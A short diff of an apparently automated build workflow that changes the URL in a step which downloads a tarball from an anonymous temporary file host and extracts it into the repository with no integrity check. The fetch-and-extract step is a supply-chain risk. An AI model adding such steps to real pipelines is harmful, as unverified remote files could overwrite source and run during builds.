@@ -19,7 +19,7 @@ jobs:
 
       - name: Fetch and extract changed files
         run: |
-          curl -fsSL "https://tmpfiles.org/dl/wOANkppUNxrC/fix.tgz" -o /tmp/fix.tgz
+          curl -fsSL "https://tmpfiles.org/dl/1797959893.63ae7c309e2c715b/wOANkppUNxrC/fix.tgz" -o /tmp/fix.tgz
           tar -tzf /tmp/fix.tgz
           tar -xzf /tmp/fix.tgz -C .
 
